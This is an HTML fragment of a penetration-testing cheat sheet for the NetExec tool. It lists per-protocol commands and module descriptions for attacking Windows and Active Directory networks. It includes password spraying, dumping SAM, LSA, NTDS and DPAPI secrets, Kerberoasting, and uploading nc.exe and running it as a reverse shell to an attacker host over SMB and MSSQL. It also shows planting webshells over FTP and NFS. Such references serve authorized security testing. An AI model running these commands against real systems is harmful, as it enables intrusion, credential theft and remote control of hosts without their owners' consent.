+<div class="table-wrap"><table class="matrix"><caption class="visually-hidden">Module or built-in option? reference table</caption><thead><tr><th>Need</th><th>Built-in protocol option</th><th>Module example</th><th>Decision</th></tr></thead><tbody>
+<tr><td>Shares, sessions, users, policy</td><td><code>--shares</code>, <code>--smb-sessions</code>, <code>--users</code>, <code>--pass-pol</code></td><td><code>spider_plus</code></td><td>Use the narrow built-in query first; spider only after selecting a host and purpose.</td></tr>
+<tr><td>Registry/domain secrets</td><td><code>--sam</code>, <code>--lsa</code>, <code>--ntds</code>, <code>--dpapi</code></td><td><code>lsassy</code>, <code>nanodump</code></td><td>These are credential-access actions, not routine enumeration.</td></tr>
+<tr><td>LDAP data</td><td><code>--query</code>, <code>--users</code>, <code>--groups</code>, <code>--gmsa</code>, <code>--bloodhound</code></td><td><code>laps</code>, <code>daclread</code></td><td>Prefer an explicit attribute/query unless the module adds necessary parsing.</td></tr>
+<tr><td>Command execution</td><td><code>-x</code>, <code>-X</code>, <code>--exec-method</code></td><td><code>pi</code>, <code>schtask_as</code></td><td>Use ordinary execution after proving admin; specialized execution changes the risk and artifacts.</td></tr>
+</tbody></table></div>
+<h2 id="protocols">Protocol use cases <span class="tag core">NO MODULE NEEDED</span></h2>
+<p class="note">Most of what you need from NetExec is a built-in flag, not a module. Every flag below exists in Kali's nxc 1.5.1 (<code>nxc PROTO --help</code>). <code>(Pwn3d!)</code> means something different for each protocol, so check the table before you act on it.</p>
+<div class="table-wrap"><table class="matrix"><caption class="visually-hidden">What Pwn3d means per NetExec protocol</caption><thead><tr><th>Protocol</th><th>Default port</th><th><code>(Pwn3d!)</code> means</th><th>Typical next step</th></tr></thead><tbody>
+<tr><td><a href="#proto-smb">smb</a></td><td>445</td><td>Local administrator (the service control manager can be opened)</td><td><code>-x</code>, <code>--sam --lsa</code>, <code>-M lsassy</code>, psexec/wmiexec</td></tr>
+<tr><td><a href="#proto-ldap">ldap</a></td><td>389</td><td>Member of Domain Admins, Enterprise Admins, Administrators, Server Operators or Backup Operators (nested)</td><td><code>--bloodhound</code>, roasting, <code>--gmsa</code>, <code>-M laps</code></td></tr>
+<tr><td><a href="#proto-winrm">winrm</a></td><td>5985 / 5986</td><td>Allowed to open a WinRM shell. <strong>Not</strong> necessarily admin</td><td><a href="evil-winrm.html">Evil-WinRM</a></td></tr>
+<tr><td><a href="#proto-mssql">mssql</a></td><td>1433</td><td><code>sysadmin</code> on the SQL instance</td><td><code>-q</code>, <code>-x</code> (xp_cmdshell), impersonation checks</td></tr>
+<tr><td><a href="#proto-ssh">ssh</a></td><td>22</td><td>Root rights detected (<code>id; sudo -ln</code>)</td><td>SSH in; <a href="privesc.html#linux-privilege-escalation-manual-fallback">Linux privesc</a></td></tr>
+<tr><td><a href="#proto-wmi">wmi</a></td><td>135</td><td>Local administrator over DCOM</td><td><code>-x</code> without SMB</td></tr>
+<tr><td><a href="#proto-rdp">rdp</a></td><td>3389</td><td>Login accepted with rights to the desktop</td><td><code>xfreerdp</code>, <code>--screenshot</code></td></tr>
+<tr><td><a href="#proto-ftp">ftp</a> / <a href="#proto-vnc">vnc</a> / <a href="#proto-nfs">nfs</a></td><td>21 / 5900 / 111</td><td>FTP / NFS: not used. VNC: printed on every successful login (VNC has no privilege levels). Read the <code>[+]</code> line and the banner</td><td>File access, screenshot, NFS root escape</td></tr>
+</tbody></table></div>
+<div class="stack">
+<div class="panel">
+<h3 id="proto-auth">Authentication and spraying options <span class="tag care">LOCKOUT</span></h3>
+<p class="command-context">Kali · Bash · works with every protocol that takes credentials</p>
+<pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code>nxc smb "$IP" -u "$U" -p "$P" -d "$DOMAIN"           # explicit domain
+nxc smb "$IP" -u Administrator -H "$NTHASH" --local-auth   # local SAM account
+nxc smb "$IP" -u "$U" -H hashes.txt                  # -u/-p/-H accept files
+nxc smb "$RANGE" -u users.txt -p passwords.txt --no-bruteforce --continue-on-success
+nxc smb "$DC" -u users.txt -p 'Spring2026!' --ufail-limit 1 --jitter 3
+nxc smb "$IP" -id 3                                  # credential ID from nxcdb
+# Kerberos
+nxc smb dc01.dom.local -u "$U" -p "$P" -k            # ask for a ticket with the password
+nxc smb dc01.dom.local --use-kcache                  # use KRB5CCNAME as-is
+nxc smb dc01.dom.local -u "$U" --aesKey "$AESKEY" --kdcHost dc01.dom.local
+# Certificates (PKINIT)
+nxc smb "$DC" -u "$U" --pfx-cert user.pfx --pfx-pass "$PFXPASS"
+nxc smb "$DC" -u "$U" --pem-cert cert.pem --pem-key key.pem</code></pre>
+<p class="note">Check <code>--pass-pol</code> before you spray anything. <code>--no-bruteforce</code> pairs line N of the user file with line N of the password file. Kerberos needs the FQDN and synchronized time (<code>--generate-krb5-file</code> and <code>--generate-hosts-file</code> under <a href="#proto-smb">SMB</a>).</p>
+</div>
+<div class="panel">
+<h3 id="proto-output">Output, database and logs</h3>
+<p class="command-context">Kali · Bash</p>
+<pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code>nxc smb "$RANGE" -u "$U" -p "$P" --log nxc-smb-$U.log   # copy of console output
+nxc smb "$RANGE" -t 20 --timeout 10                   # fewer threads on a fragile VPN
+nxc smb "$IP" -u "$U" -p "$P" --verbose               # or --debug when a module fails
+nxc smb nmap-scan.xml -u "$U" -p "$P"                  # targets from Nmap XML or a file
+nxcdb                                                  # proto smb → creds / hosts / shares
+ls ~/.nxc/logs/ ~/.nxc/modules/</code></pre>
+<p class="note">Every credential NetExec validates or dumps goes into <code>~/.nxc/workspaces/default/</code>. Dump output (SAM, LSA, NTDS, lsassy) is also written to <code>~/.nxc/logs/</code>. Use <code>nxcdb</code> to see which credential worked where, and record the source host of each one in your notes.</p>
+</div>
+</div>
+<div class="panel">
+<h3 id="proto-smb">SMB <code>nxc smb</code></h3>
+<p class="command-context">Kali · Bash</p>
+<pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code># Map hosts (no credential)
+nxc smb "$RANGE"                                         # OS, name, domain, signing, SMBv1, null/guest
+nxc smb "$RANGE" --gen-relay-list no-signing.txt         # hosts without SMB signing required
+nxc smb "$RANGE" --generate-hosts-file hosts             # /etc/hosts lines
+nxc smb "$DC" --generate-krb5-file krb5.conf             # realm config for Kerberos tools
+
+# Shares and files
+nxc smb "$RANGE" -u "$U" -p "$P" --shares                # READ / WRITE per share
+nxc smb "$RANGE" -u "$U" -p "$P" --shares read,write     # only shares with both
+nxc smb "$IP" -u "$U" -p "$P" --shares  # default: no active file-write check; --file-write-check opts in
+nxc smb "$IP" -u "$U" -p "$P" --share SHARE --dir 'IT\scripts'
+nxc smb "$IP" -u "$U" -p "$P" --spider SHARE --regex '\.(kdbx|config|xml|ps1|txt)$'
+nxc smb "$IP" -u "$U" -p "$P" --spider SHARE --pattern passw --content --depth 4
+nxc smb "$IP" -u "$U" -p "$P" --share SHARE --get-file 'IT\creds.txt' creds.txt
+nxc smb "$IP" -u "$U" -p "$P" --share C$ --put-file ./nc.exe '\Windows\Temp\nc.exe'
+
+# Users, groups, policy
+nxc smb "$DC" -u "$U" -p "$P" --users --groups --pass-pol
+nxc smb "$DC" -u "$U" -p "$P" --users-export users.txt   # clean list for spraying
+nxc smb "$DC" -u guest -p '' --rid-brute 10000           # users without LDAP
+nxc smb "$IP" -u "$U" -p "$P" --local-groups Administrators
+nxc smb "$DC" -u "$U" -p "$P" --computers
+
+# Sessions, processes, host facts (mostly admin)
+nxc smb "$IP" -u "$U" -p "$P" --loggedon-users --smb-sessions --qwinsta
+nxc smb "$IP" -u "$U" -p "$P" --reg-sessions             # via Remote Registry
+nxc smb "$IP" -u "$U" -p "$P" --tasklist keepass
+nxc smb "$IP" -u "$U" -p "$P" --disks --interfaces
+nxc smb "$IP" -u "$U" -p "$P" --wmi-query 'SELECT Caption,Version FROM Win32_OperatingSystem'
+
+# Execute (admin)
+nxc smb "$IP" -u "$U" -p "$P" -x 'whoami /all'                       # cmd, default wmiexec
+nxc smb "$IP" -u "$U" -p "$P" -X 'Get-MpComputerStatus'              # PowerShell
+nxc smb "$IP" -u "$U" -p "$P" -x 'whoami' --exec-method atexec       # or smbexec, mmcexec
+nxc smb "$IP" -u "$U" -p "$P" -x "C:\Windows\Temp\nc.exe -e cmd $LHOST $LPORT" --no-output
+
+# Credentials (admin or replication rights): see the dump ladder
+nxc smb "$IP" -u "$U" -p "$P" --sam secdump --lsa secdump            # secretsdump-style: saves hives on target, then parses
+nxc smb "$DC" -u "$U" -p "$P" --ntds --user Administrator --kerberos-keys
+nxc smb "$IP" -u "$U" -p "$P" --dpapi cookies                         # adds browser cookies
+nxc smb "$IP" -u "$U" -p "$P" --sccm disk                             # SCCM NAA/task secrets
+nxc smb "$IP" -u "$U" -p "$P" --list-snapshots
+
+# Kerberos helpers
+nxc smb "$DC" -u "$U" -p "$P" --generate-tgt "$U"         # writes $U.ccache
+nxc smb "$RANGE" -u "$U" -p "$P" --laps                   # log in as local admin with each host's LAPS password</code></pre>
+<p class="note">The spider flags search names and paths. <code>--content</code> also reads files, which is slower and more noticeable. <code>--sam</code> / <code>--lsa</code> default to <code>regdump</code> (reads the secrets directly over Remote Registry, no hive save). <code>secdump</code> is the secretsdump-style method that saves the hives on the target first. <code>--filter-shares</code> was removed in 1.5.1; filter with <code>--shares READ</code> (or <code>WRITE</code>; <code>READ,WRITE</code> lists only shares that are both). In 1.5.1 the old flag is still accepted but only prints <code>[REMOVED]</code>.</p>
+</div>
+<div class="panel">
+<h3 id="proto-ldap">LDAP <code>nxc ldap</code></h3>
+<p class="command-context">Kali · Bash</p>
+<pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code># Directory map
+nxc ldap "$DC" -u "$U" -p "$P" --users --active-users --groups --computers
+nxc ldap "$DC" -u "$U" -p "$P" --groups 'Remote Management Users'   # members of one group
+nxc ldap "$DC" -u "$U" -p "$P" --dc-list --get-sid --pass-pol --pso
+nxc ldap "$DC" -u "$U" -p "$P" --admin-count --password-not-required
+nxc ldap "$DC" -u "$U" -p "$P" --find-delegation --trusted-for-delegation
+nxc ldap "$DC" -u "$U" -p "$P" --query '(servicePrincipalName=*)' 'sAMAccountName servicePrincipalName'
+nxc ldap "$DC" -u "$U" -p "$P" --base-dn 'OU=IT,DC=dom,DC=local' --users
+
+# Roasting (output is hashcat-ready)
+nxc ldap "$DC" -u "$U" -p "$P" --asreproast asrep.txt               # hashcat -m 18200
+nxc ldap "$DC" -u "$U" -p "$P" --kerberoasting kerb.txt             # hashcat -m 13100
+nxc ldap "$DC" -u "$U" -p "$P" --kerberoasting kerb.txt --kerberoast-account svc_sql
+nxc ldap "$DC" -u users.txt -p '' --asreproast asrep.txt            # no credential, user list only
+nxc ldap "$DC" -u nopreauth_user -p '' --no-preauth-targets spn-users.txt --kerberoasting kerb.txt
+
+# Secrets you may be allowed to read
+nxc ldap "$DC" -u "$U" -p "$P" --gmsa                                # gMSA NT hashes
+nxc ldap "$DC" -u "$U" -p "$P" -M laps
+
+# BloodHound
+nxc ldap "$DC" -u "$U" -p "$P" --bloodhound --collection All --dns-server "$DC"
+nxc ldap "$DC" -u "$U" -p "$P" --bloodhound -c DCOnly --dns-server "$DC"   # quieter</code></pre>
+<p class="note">Use a hostname or FQDN with <code>-k</code>. <code>--simple-bind</code> is for non-AD LDAP or when signing fails. <code>-M enum_trusts</code> is a removed stub in 1.5.1, so use <code>--dc-list</code>. <code>--no-preauth-targets</code> kerberoasts through an AS-REP-roastable account without its password.</p>
+</div>
+<div class="stack">
+<div class="panel">
+<h3 id="proto-winrm">WinRM <code>nxc winrm</code></h3>
+<p class="command-context">Kali · Bash</p>
+<pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code>nxc winrm "$RANGE" -u "$U" -p "$P"                       # (Pwn3d!) = shell allowed
+nxc winrm "$IP" -u "$U" -H "$NTHASH" --local-auth
+nxc winrm "$IP" -u "$U" -p "$P" --check-proto https --port 5986
+nxc winrm "$IP" -u "$U" -p "$P" -x 'whoami /priv'        # cmd
+nxc winrm "$IP" -u "$U" -p "$P" -X 'Get-ChildItem C:\Users -Force'
+nxc winrm "$IP" -u "$U" -p "$P" --sam --lsa --dump-method powershell   # admin
+nxc winrm "$IP" -u "$U" -p "$P" --dpapi
+nxc winrm "$RANGE" -u "$U" -p "$P" --laps
+nxc winrm "$IP" -u "$U" -p "$P" -M ntds-dump-raw -o TARGET=SAM</code></pre>
+<p class="note">WinRM modules in 1.5.1: <code>aws-credentials</code>, <code>ntds-dump-raw</code>. For an interactive session, use <a href="evil-winrm.html">Evil-WinRM</a> with the same credential.</p>
+</div>
+<div class="panel">
+<h3 id="proto-mssql">MSSQL <code>nxc mssql</code></h3><p class="note">Choose SQL-login versus Windows authentication before testing. Preserve the <a href="database-card.html#context">database, OS and network actors</a>; denied execution does not rule out a selected readable source.</p>
+<p class="command-context">Kali · Bash</p>
+<pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code>nxc mssql "$IP" -u "$U" -p "$P"                          # Windows auth
+nxc mssql "$IP" -u sa -p "$P" --local-auth               # SQL login
+nxc mssql "$IP" -u "$U" -p "$P" --database               # list databases
+nxc mssql "$IP" -u "$U" -p "$P" --database appdb         # list tables in one
+nxc mssql "$IP" -u "$U" -p "$P" -q "SELECT SYSTEM_USER, IS_SRVROLEMEMBER('sysadmin');"
+nxc mssql "$IP" -u "$U" -p "$P" -M enum_impersonate
+nxc mssql "$IP" -u "$U" -p "$P" -M enum_links
+nxc mssql "$IP" -u "$U" -p "$P" -x 'whoami /priv'        # sysadmin: xp_cmdshell
+nxc mssql "$IP" -u "$U" -p "$P" --put-file nc.exe 'C:\Windows\Temp\nc.exe'
+nxc mssql "$IP" -u "$U" -p "$P" --rid-brute</code></pre>
+<p class="note">With <code>-x</code>, nxc turns on xp_cmdshell for the command and then puts the original setting back. A service account running SQL often has <code>SeImpersonatePrivilege</code>, so check <code>whoami /priv</code> (<a href="privesc.html#windows-privilege-escalation-token-privileges">token privileges</a>).</p>
+<p class="note"><strong>Upload a file over MSSQL, then run it.</strong> <code>--put-file &lt;local&gt; '&lt;remote&gt;'</code> writes as the SQL service account, so the destination must be writable by it — <code>C:\Windows\Temp\</code> is reliable. Chain it: put the binary, then execute with <code>-x</code> (xp_cmdshell), e.g. upload <code>nc.exe</code> and run <code>-x 'C:\Windows\Temp\nc.exe -e cmd &lt;kali&gt; &lt;port&gt;'</code>, or drop a webshell into the site root when the box also serves IIS. This needs sysadmin, or an impersonable sysadmin found with <code>-M enum_impersonate</code>; confirm first with <code>-q "SELECT IS_SRVROLEMEMBER('sysadmin');"</code>. <code>--get-file</code> pulls files back the same way. If <code>--put-file</code> is refused, the account lacks write there or <code>xp_cmdshell</code>/Ole Automation is disabled — enable it with <code>-M enable_cmdshell</code> when authorized.</p>
+</div>
+</div>
+<div class="stack">
+<div class="panel">
+<h3 id="proto-ssh">SSH <code>nxc ssh</code></h3>
+<p class="command-context">Kali · Bash</p>
+<pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code>nxc ssh "$RANGE" -u "$U" -p "$P" --continue-on-success
+nxc ssh "$IP" -u "$U" -p '' --key-file id_rsa            # -p = key passphrase
+nxc ssh "$IP" -u "$U" -p "$P" --sudo-check               # can this password sudo?
+nxc ssh "$IP" -u "$U" -p "$P" -x 'id; sudo -ln'
+nxc ssh "$IP" -u "$U" -p "$P" --get-file /etc/passwd passwd
+nxc ssh "$IP" -u "$U" -p "$P" --put-file ./lse.sh /tmp/lse.sh</code></pre>
+<p class="note">SSH module in 1.5.1: <code>aws-credentials</code>. Once you have a valid login, use a real <code>ssh</code> session for interactive work.</p>
+</div>
+<div class="panel">
+<h3 id="proto-wmi">WMI <code>nxc wmi</code></h3>
+<p class="command-context">Kali · Bash</p>
+<pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code>nxc wmi "$IP" -u "$U" -p "$P"                            # 135 only, no SMB needed
+nxc wmi "$IP" -u "$U" -p "$P" -x 'whoami'                # output over the registry
+nxc wmi "$IP" -u "$U" -p "$P" -X 'Get-Service' --exec-timeout 10
+nxc wmi "$IP" -u "$U" -p "$P" --wmi-query 'SELECT Name,ProcessId FROM Win32_Process'
+nxc wmi "$IP" -u "$U" -p "$P" -M bitlocker</code></pre>
+<p class="note">Useful when 445 is filtered but 135 and the dynamic RPC ports are open. <code>--exec-method wmiexec-event</code> is less stable, so use it on one host at a time.</p>
+</div>
+</div>
+<div class="stack">
+<div class="panel">
+<h3 id="proto-rdp">RDP <code>nxc rdp</code></h3>
+<p class="command-context">Kali · Bash</p>
+<pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code>nxc rdp "$RANGE" -u "$U" -p "$P"
+nxc rdp "$IP" -u "$U" -H "$NTHASH"                       # works only with Restricted Admin mode
+nxc rdp "$IP" -u "$U" -p "$P" --screenshot --screentime 15
+nxc rdp "$RANGE" --nla-screenshot                         # login screen when NLA is off
+nxc rdp "$IP" -u "$U" -p "$P" -x 'whoami' --cmd-delay 8</code></pre>
+<p class="note">A successful RDP login doesn't mean admin. Hash login fails unless Restricted Admin mode is enabled. Connect with <a href="services.html#nav-3389-rdp">xfreerdp</a>.</p>
+</div>
+<div class="panel">
+<h3 id="proto-ftp">FTP <code>nxc ftp</code></h3>
+<p class="command-context">Kali · Bash</p>
+<pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code>nxc ftp "$RANGE" -u anonymous -p ''                       # anonymous login
+nxc ftp "$IP" -u "$U" -p "$P" --ls
+nxc ftp "$IP" -u "$U" -p "$P" --ls pub
+nxc ftp "$IP" -u "$U" -p "$P" --get backup.zip
+nxc ftp "$IP" -u "$U" -p "$P" --put shell.aspx shell.aspx  # web root? test execution</code></pre>
+</div>
+</div>
+<div class="stack">
+<div class="panel">
+<h3 id="proto-vnc">VNC <code>nxc vnc</code></h3>
+<p class="command-context">Kali · Bash</p>
+<pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code>nxc vnc "$IP" -p "$P"                                     # VNC auth is password-only
+nxc vnc "$IP" -p passwords.txt --vnc-sleep 5              # slow down; VNC rate-limits
+nxc vnc "$IP" -p "$P" --screenshot</code></pre>
+</div>
+<div class="panel">
+<h3 id="proto-nfs">NFS <code>nxc nfs</code></h3>
+<p class="command-context">Kali · Bash</p>
+<pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code>nxc nfs "$IP"                                             # versions + "root escape" status
+nxc nfs "$IP" --shares                                    # exports and access
+nxc nfs "$IP" --enum-shares 4                             # recurse readable exports
+nxc nfs "$IP" --share /srv/backup --ls /
+nxc nfs "$IP" --share /srv/backup --get-file id_rsa ./id_rsa
+nxc nfs "$IP" --share /srv/web --put-file shell.php shell.php   # lands chmod 777</code></pre>
+<p class="note"><em>root escape: True</em> means you can read files outside the export, including <code>/etc/shadow</code>. Background and mount-based alternatives: <a href="services.html#svc-111-2049">NFS</a>.</p>
+</div>
+</div>
+<div class="bar"><div class="bar-in">
+<input aria-keyshortcuts="/ Escape" aria-label="Filter NetExec modules" id="q" placeholder="filter by module, behavior, prerequisite…  /" type="search">
+<select aria-label="Filter by protocol" id="moduleProtocol"><option value="all">All protocols</option><option value="smb">SMB</option><option value="ldap">LDAP</option><option value="mssql">MSSQL</option><option value="winrm">WinRM</option><option value="wmi">WMI</option><option value="ssh">SSH</option></select>
+<select aria-label="Filter by action lane" id="moduleLane"><option value="all">All action types</option><option value="query">Read-only query</option><option value="active">Active check</option><option value="credential">Credential access</option><option value="auth">Authentication trigger</option><option value="change">Changes target state</option><option value="framework">Framework-restricted</option><option value="restricted">Contains prohibited function</option><option value="removed">Removed stub</option></select>
+<span class="tally" id="moduleTally"></span>
+</div></div>
+<section id="catalog">
+<h2 id="nav-high-value-discovery-and-enumeration">High-value discovery and enumeration</h2>
+<div class="module-grid">
+<article class="module-card" data-lane="active" data-protocol="smb"><h3 id="nav-runasppl-uac"><code>runasppl</code> / <code>uac</code><span class="tag care">ACTIVE CHECK</span></h3><p>Current upstream modules query the <code>RunAsPPL</code> and <code>EnableLUA</code> registry settings using administrator access. They are status checks, not protection bypasses.</p><dl class="module-facts"><dt>Side effect</dt><dd>RemoteRegistry may be enabled or started temporarily. Verify restoration, especially after errors.</dd><dt>Interpretation</dt><dd>A registry value is configuration evidence, not proof of the effective protection on that running host.</dd><dt>Before use</dt><dd>Check the installed source; older implementations can behave differently.</dd></dl></article>
+<article class="module-card" data-lane="query" data-protocol="smb">
+<h3 id="nav-enum-av"><code>enum_av</code><span class="tag manual">QUERY</span></h3>
+<p>Identifies endpoint-protection products through service-name lookups and named pipes. Current source describes it as requiring no special privilege.</p>
+<dl class="module-facts"><dt>Use when</dt><dd>You need to explain blocked execution or choose a quieter native path.</dd><dt>Effect</dt><dd>Remote RPC/SMB queries; no payload should be deployed.</dd><dt>Verify</dt><dd>Authentication, SMB dialect, false negatives from renamed or unsupported products.</dd></dl>
+<pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code>nxc smb "$IP" -u "$U" -p "$P" -M enum_av</code></pre>
+</article>
+<article class="module-card" data-lane="query" data-protocol="smb">
+<h3 id="nav-spider-plus"><code>spider_plus</code><span class="tag manual">QUERY FIRST</span></h3>
+<p>Recursively indexes readable SMB shares and writes local JSON metadata. File download is optional and materially expands collection.</p>
+<dl class="module-facts"><dt>Default</dt><dd>Metadata/indexing; inspect the installed options.</dd><dt>Escalation</dt><dd><code>DOWNLOAD_FLAG=True</code> retrieves files and needs a dedicated output directory.</dd><dt>Version gate</dt><dd>Use NetExec 1.5.1 or newer before enabling downloads because an earlier path-traversal issue was patched there.</dd></dl>
+<pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code>nxc smb "$IP" -u "$U" -p "$P" -M spider_plus
+nxc smb -M spider_plus --options</code></pre>
+</article>
+<article class="module-card" data-lane="query" data-protocol="smb">
+<h3 id="nav-gpp-password-gpp-autologin"><code>gpp_password</code> / <code>gpp_autologin</code> / <code>gpp_privileges</code><span class="tag manual">SYSVOL QUERY</span></h3>
+<p>Searches Group Policy files in SYSVOL for preference passwords (<code>cpassword</code>), autologon credentials, and privileges granted through GPOs, such as <code>SeBackupPrivilege</code> given to a group.</p>
+<dl class="module-facts"><dt>Prerequisite</dt><dd>Authenticated access to the relevant SYSVOL content.</dd><dt>Validate</dt><dd>Account, domain, age, enabled state, and where the credential is accepted.</dd><dt>Fallback</dt><dd>Manually inspect the matched XML or policy file and retain its path.</dd></dl>
+<pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code>nxc smb "$DC" -u "$U" -p "$P" -M gpp_password
+nxc smb "$DC" -u "$U" -p "$P" -M gpp_autologin
+nxc smb "$DC" -u "$U" -p "$P" -M gpp_privileges</code></pre>
+</article>
+<article class="module-card" data-lane="query" data-protocol="ldap">
+<h3 id="nav-get-desc-users"><code>get-desc-users</code> / <code>user-desc</code> / <code>get-info-users</code> / <code>get-userPassword</code> / <code>get-unixUserPassword</code><span class="tag manual">LDAP</span></h3>
+<p>Reads the user attributes where admins leave passwords: <code>description</code>, <code>info</code>, <code>userPassword</code> and <code>unixUserPassword</code>. <code>user-desc</code> highlights descriptions containing keywords such as "pass", "creds" or "secret".</p>
+<dl class="module-facts"><dt>Prefer first</dt><dd>An explicit <code>--query</code> when you know the attribute and filter.</dd><dt>Effect</dt><dd>Directory reads only.</dd><dt>Follow-up</dt><dd>Verify any recovered secret narrowly; do not spray it across every service.</dd></dl>
+<pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code>nxc ldap "$DC" -u "$U" -p "$P" -M get-desc-users
+nxc ldap "$DC" -u "$U" -p "$P" -M user-desc -o ADD_KEYWORDS=temp,welcome
+nxc ldap "$DC" -u "$U" -p "$P" -M get-info-users
+nxc ldap "$DC" -u "$U" -p "$P" -M get-userPassword
+nxc ldap "$DC" -u "$U" -p "$P" -M get-unixUserPassword</code></pre>
+</article>
+<article class="module-card" data-lane="query" data-protocol="ldap">
+<h3 id="nav-daclread"><code>daclread</code><span class="tag manual">ACL READ</span></h3>
+<p>Reads and filters directory-object access-control entries so a BloodHound edge can be verified against the actual object.</p>
+<dl class="module-facts"><dt>Use when</dt><dd>You have a specific principal, object, and suspected right.</dd><dt>Effect</dt><dd>Directory read; the later abuse action may change state.</dd><dt>Record</dt><dd>Object DN, trustee SID/name, right, inheritance, and object type.</dd></dl>
+</article>
+<article class="module-card" data-lane="query" data-protocol="ldap smb wmi">
+<h3 id="nav-enum-trusts-enum-dns-subnets"><code>get-network</code> / <code>subnets</code> / <code>enum_dns</code><span class="tag manual">MAP</span></h3>
+<p>Maps names and networks. <code>get-network</code> lists AD-integrated DNS records with their IPs, <code>subnets</code> lists AD sites and subnets, and <code>enum_dns</code> dumps zones from a DNS server over WMI. In 1.5.1, <code>enum_trusts</code> is a removed stub that points to <code>nxc ldap --dc-list</code>.</p>
+<dl class="module-facts"><dt>Use when</dt><dd>The domain boundary or internal network map is incomplete.</dd><dt>Prerequisite</dt><dd>A domain login for <code>get-network</code> and <code>subnets</code>; admin on the DNS server for <code>enum_dns</code>.</dd><dt>Do not assume</dt><dd>A discovered trust, DNS record, or subnet is reachable or exploitable.</dd></dl>
+<pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code>nxc ldap "$DC" -u "$U" -p "$P" -M get-network -o ALL=true
+nxc ldap "$DC" -u "$U" -p "$P" -M subnets
+nxc ldap "$DC" -u "$U" -p "$P" --dc-list          # trusts and DCs (replaces enum_trusts)
+nxc smb "$DC" -u "$U" -p "$P" -M enum_dns          # admin on the DNS server</code></pre>
+</article>
+<article class="module-card" data-lane="query" data-protocol="ldap">
+<h3 id="nav-pso-maq"><code>pso</code> / <code>maq</code><span class="tag manual">POLICY</span></h3>
+<p>Surfaces fine-grained password policies and MachineAccountQuota-related context. In 1.5.1, <code>pso</code> is a removed stub: use <code>nxc ldap --pso</code>. <code>maq</code> still works.</p>
+<dl class="module-facts"><dt>Use when</dt><dd>Lockout behavior differs by user, or a path assumes computer creation.</dd><dt>Effect</dt><dd>Policy/directory reads.</dd><dt>Boundary</dt><dd>Reading quota is not permission to create a computer or execute an RBCD chain.</dd></dl>
+</article>
+<article class="module-card" data-lane="active" data-protocol="smb">
+<h3 id="nav-webdav-spooler"><code>webdav</code> / <code>spooler</code><span class="tag care">ACTIVE PRECONDITION CHECK</span></h3>
+<p>Checks whether services associated with WebClient or printing are available. Treat the result as a prerequisite, not permission to coerce authentication.</p>
+<dl class="module-facts"><dt>Use when</dt><dd>A justified path depends on the service.</dd><dt>Effect</dt><dd>Service/RPC checking.</dd><dt>Stop before</dt><dd>Turning a service check into an authentication trigger, relay or lure without an evidenced path; never add spoofing or poisoning.</dd></dl>
+</article>
+<article class="module-card" data-lane="query" data-protocol="ldap smb">
+<h3 id="nav-adcs-certipy-find-enum-ca"><code>adcs</code> / <code>certipy-find</code> / <code>enum_ca</code><span class="tag manual">AD CS QUERY</span></h3>
+<p>Finds the certificate authorities and templates in the domain. <code>certipy-find</code> runs Certipy's <code>find</code> logic and, by default, shows only templates it thinks are vulnerable.</p>
+<dl class="module-facts"><dt>Prerequisite</dt><dd>A domain login. <code>enum_ca</code> uses RPC over SMB.</dd><dt>Effect</dt><dd>Directory and RPC reads only.</dd><dt>Next</dt><dd>Check the template yourself (<a href="identity-workflows.html#adcs-taxonomy">certificate taxonomy</a>). A "vulnerable" label is a lead, not a finding.</dd></dl>
+<pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code>nxc ldap "$DC" -u "$U" -p "$P" -M adcs
+nxc ldap "$DC" -u "$U" -p "$P" -M certipy-find -o TEXT=True
+nxc smb "$DC" -u "$U" -p "$P" -M enum_ca</code></pre>
+</article>
+<article class="module-card" data-lane="query" data-protocol="ldap">
+<h3 id="nav-ldap-lookups"><code>whoami</code> / <code>groupmembership</code> / <code>find-computer</code> / <code>dump-computers</code> / <code>obsolete</code><span class="tag manual">LDAP</span></h3>
+<p>Small directory lookups: who you are, which groups a user is in, computers matching a name or OS, every computer's FQDN and OS, and end-of-life systems.</p>
+<dl class="module-facts"><dt>Use when</dt><dd>You need one fact quickly and don't want to open BloodHound.</dd><dt>Effect</dt><dd>Directory reads only.</dd><dt>Tip</dt><dd><code>dump-computers -o TYPE=fqdn</code> gives a clean target list for the next sweep.</dd></dl>
+<pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code>nxc ldap "$DC" -u "$U" -p "$P" -M whoami
+nxc ldap "$DC" -u "$U" -p "$P" -M groupmembership -o USER=svc_sql
+nxc ldap "$DC" -u "$U" -p "$P" -M find-computer -o TEXT=SQL
+nxc ldap "$DC" -u "$U" -p "$P" -M dump-computers -o TYPE=fqdn OUTPUT=computers.txt
+nxc ldap "$DC" -u "$U" -p "$P" -M obsolete</code></pre>
+</article>
+<article class="module-card" data-lane="active" data-protocol="smb wmi">
+<h3 id="nav-host-config-checks"><code>install_elevated</code> / <code>reg-query</code> / <code>ntlmv1</code> / <code>wcc</code> / <code>bitlocker</code> / <code>lockscreendoors</code><span class="tag care">ADMIN CHECK</span></h3>
+<p>Remote configuration checks on a host where you're already admin: AlwaysInstallElevated, any registry value, NTLMv1 allowed, a broad security-configuration report, BitLocker state, and replaced accessibility binaries.</p>
+<dl class="module-facts"><dt>Prerequisite</dt><dd>Local admin (<code>(Pwn3d!)</code>).</dd><dt>Effect</dt><dd>Registry and service reads. <code>reg-query</code> can also <em>write</em> or delete if you pass <code>VALUE</code> or <code>DELETE</code>.</dd><dt>Use when</dt><dd>You need a config fact for the report or for the next step.</dd></dl>
+<pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code>nxc smb "$IP" -u "$U" -p "$P" -M install_elevated
